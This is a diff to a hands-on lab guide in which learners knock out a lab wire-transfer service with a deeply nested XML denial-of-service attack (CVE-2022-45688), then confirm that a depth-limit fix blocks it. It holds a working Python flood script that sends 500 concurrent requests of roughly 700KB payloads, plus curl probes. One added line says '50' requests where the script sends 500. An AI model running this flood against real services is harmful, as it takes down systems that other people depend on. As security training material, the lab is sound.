@@ -298,29 +298,63 @@ curl -sk -X POST "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_do
 
 You should see a JSON response — the app is healthy.
 
-Now send 50 concurrent requests with deeply nested XML (50,000 levels each). This is the DoS attack:
+Now launch the DoS attack — 500 concurrent requests with deeply nested XML (100,000 levels each, ~700KB per request):
 
 [source,bash,role=execute,subs=attributes+]
 ----
-python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)" > /tmp/dos-payload.xml
-for i in $(seq 1 50); do
-  curl -sk -o /dev/null --max-time 30 -X POST \
-    "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
-    -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml &
-done
-echo "Attack launched — waiting for all requests to complete..."
-wait
-echo "Done. Try a normal request now:"
-curl -sk -w "\nHTTP %{http_code}" -X POST \
-  "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
-  -H "Content-Type: text/xml" -d "<msg>alive?</msg>"
+python3 -c "
+import concurrent.futures, urllib.request, ssl, time
+URL = 'https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse'
+ctx = ssl._create_unverified_context()
+open('/tmp/dos-payload.xml','w').write('<a>'*100000 + 'x' + '</a>'*100000)
+payload = open('/tmp/dos-payload.xml','rb').read()
+def attack(i):
+    try:
+        req = urllib.request.Request(URL, data=payload, headers={'Content-Type': 'text/xml'})
+        resp = urllib.request.urlopen(req, context=ctx, timeout=60)
+        return i, resp.status
+    except urllib.error.HTTPError as e:
+        return i, e.code
+    except Exception as e:
+        return i, type(e).__name__
+print(f'Payload: {len(payload)} bytes, 500 concurrent requests...')
+with concurrent.futures.ThreadPoolExecutor(max_workers=500) as pool:
+    futures = {pool.submit(attack, i): i for i in range(1, 501)}
+    for f in concurrent.futures.as_completed(futures):
+        i, code = f.result()
+        color = '\033[32m' if code in (200, 400) else '\033[31m'
+        print(f'  req {i:3d}: {color}HTTP {code}\033[0m')
+print()
+time.sleep(3)
+print('Normal request after attack:')
+try:
+    req = urllib.request.Request(URL, data=b'<msg>alive?</msg>', headers={'Content-Type': 'text/xml'})
+    resp = urllib.request.urlopen(req, context=ctx, timeout=10)
+    print(f'  \033[32mHTTP {resp.status}\033[0m - {resp.read().decode()[:50]}')
+except Exception as e:
+    print(f'  \033[31m{e}\033[0m')
+"
 ----
 
-The normal request after the attack may return an error or timeout — the deeply nested XML caused `StackOverflowError` on each request thread, overwhelming the JVM.
+You should see a mix of HTTP 500 errors, timeouts, 502s, and connection failures. The normal request after the attack will likely fail — the deeply nested XML caused `StackOverflowError` on every request thread, overwhelming the JVM.
 
-To confirm the damage, navigate to *Workloads* → *Pods* in the OpenShift Console, select the `{user}-app` namespace, and find `wire-transfer-svc-prod`. The *Restarts* column should show at least 1 — the pod crashed and was restarted by Kubernetes. Kubernetes can restart crashed pods, and you can add other defensive measures such as horizontal pod autoscaling, rate limiting, and web application firewalls — but a determined attacker sending requests faster than pods can recover can still cause outages. It is better to fix the application to reject hostile input in the first place.
+To confirm the damage, navigate to *Workloads* → *Pods* in the OpenShift Console, select the `{user}-app` namespace, and find `wire-transfer-svc-prod`. You may see one of two outcomes:
 
-This is CVE-2022-45688: a single attacker with a simple script can crash a production service. The remediation you are about to apply will fix this.
+* *`0/1 Running`* — the pod is alive but unresponsive. The JVM's thread pool is exhausted and cannot respond to readiness probes, so OpenShift marked it unready and pulled it from the Service. No traffic reaches it.
+* *Restarts ≥ 1* — the JVM ran out of memory or was killed by the OOM killer, and Kubernetes restarted the pod.
+
+Either way, the application is effectively down. Kubernetes can restart crashed pods, and you can add other defensive measures such as horizontal pod autoscaling, rate limiting, and web application firewalls — but a determined attacker sending requests faster than pods can recover can still cause outages. It is better to fix the application to reject hostile input in the first place.
+
+This is CVE-2022-45688: a single attacker with a simple script can take down a production service. The remediation you are about to apply will fix this.
+
+To recover the pod before continuing, delete it so Kubernetes creates a fresh one:
+
+[source,bash,role=execute,subs=attributes+]
+----
+oc delete pod -l app=wire-transfer-svc,tier=prod -n {user}-app
+----
+
+Wait a few moments and confirm the new pod shows `1/1 Running` before proceeding.
 ====
 
 . In the OpenShift Console, navigate to *EagleEye* → *CVE Remediations*.
@@ -632,17 +666,19 @@ image::m3-eagleeye-org-json-all-patched.png["EagleEye campaign showing all four 
 .*Optional: Re-run the attempted Denial of Service on the patched code*
 [%collapsible]
 ====
-If you ran the DoS attack before the remediation, you can now prove it no longer works. Run the same attack against the patched `wire-transfer-svc`:
+If you ran the DoS attack before the remediation, you can now prove it no longer works.
+
+First, confirm the agent's fix rejects a single deep request with a controlled error:
 
 [source,bash,role=execute,subs=attributes+]
 ----
-echo "Normal request (should return JSON):"
+echo "Normal request:"
 curl -sk -X POST "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
   -H "Content-Type: text/xml" \
   -d "<msg><data>SWIFT-SETTLEMENT</data></msg>"
 echo ""
 echo ""
-echo "Attack request (depth 300 — rejected by application limit):"
+echo "Deep request (depth 300 — should be rejected):"
 curl -sk -X POST "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
   -H "Content-Type: text/xml" \
   -d "$(python3 -c "print('<a>'*300 + 'x' + '</a>'*300)")"
@@ -650,27 +686,47 @@ curl -sk -X POST "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_do
 
 The normal request returns JSON as before. The deep request now returns HTTP 400 with a controlled error: `"swift xml nesting exceeds application limit of 256"`. The agent added an application-owned depth limit of 256 (below the library's 512 hard-stop) with pre-flight validation — the deeply nested XML is rejected before it ever reaches the parser.
 
-Now re-run the full burst attack:
+Now re-run the full burst attack — same 50 concurrent requests, same payload:
 
 [source,bash,role=execute,subs=attributes+]
 ----
-python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)" > /tmp/dos-payload.xml
-for i in $(seq 1 50); do
-  curl -sk -o /dev/null --max-time 30 -X POST \
-    "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
-    -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml &
-done
-echo "Attack launched — waiting..."
-wait
-echo "Done. Normal request:"
-curl -sk -w "\nHTTP %{http_code}" -X POST \
-  "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
-  -H "Content-Type: text/xml" -d "<msg>alive?</msg>"
+python3 -c "
+import concurrent.futures, urllib.request, ssl, time
+URL = 'https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse'
+ctx = ssl._create_unverified_context()
+open('/tmp/dos-payload.xml','w').write('<a>'*100000 + 'x' + '</a>'*100000)
+payload = open('/tmp/dos-payload.xml','rb').read()
+def attack(i):
+    try:
+        req = urllib.request.Request(URL, data=payload, headers={'Content-Type': 'text/xml'})
+        resp = urllib.request.urlopen(req, context=ctx, timeout=60)
+        return i, resp.status
+    except urllib.error.HTTPError as e:
+        return i, e.code
+    except Exception as e:
+        return i, type(e).__name__
+print(f'Payload: {len(payload)} bytes, 500 concurrent requests...')
+with concurrent.futures.ThreadPoolExecutor(max_workers=500) as pool:
+    futures = {pool.submit(attack, i): i for i in range(1, 501)}
+    for f in concurrent.futures.as_completed(futures):
+        i, code = f.result()
+        color = '\033[32m' if code in (200, 400) else '\033[31m'
+        print(f'  req {i:3d}: {color}HTTP {code}\033[0m')
+print()
+time.sleep(3)
+print('Normal request after attack:')
+try:
+    req = urllib.request.Request(URL, data=b'<msg>alive?</msg>', headers={'Content-Type': 'text/xml'})
+    resp = urllib.request.urlopen(req, context=ctx, timeout=10)
+    print(f'  \033[32mHTTP {resp.status}\033[0m - {resp.read().decode()[:50]}')
+except Exception as e:
+    print(f'  \033[31m{e}\033[0m')
+"
 ----
 
-The app stays healthy. Every attack request returns HTTP 400 (controlled rejection), and the normal request after the burst returns HTTP 200 with valid JSON. Navigate to *Workloads* → *Pods* and confirm `wire-transfer-svc-prod` has *zero* new restarts.
+Every attack request should return HTTP 400 (green — controlled rejection). The normal request after the burst returns HTTP 200 with valid JSON. Navigate to *Workloads* → *Pods* and confirm `wire-transfer-svc-prod` is still `1/1 Running` with *zero* new restarts.
 
-Same attacker, same script, same 50 concurrent requests — but now the remediated application rejects hostile input at the boundary instead of crashing.
+Same attacker, same script, same 500 concurrent requests, same payload — but now the remediated application rejects hostile input at the boundary instead of letting it reach the parser.
 ====
 
 === Verify in TPA
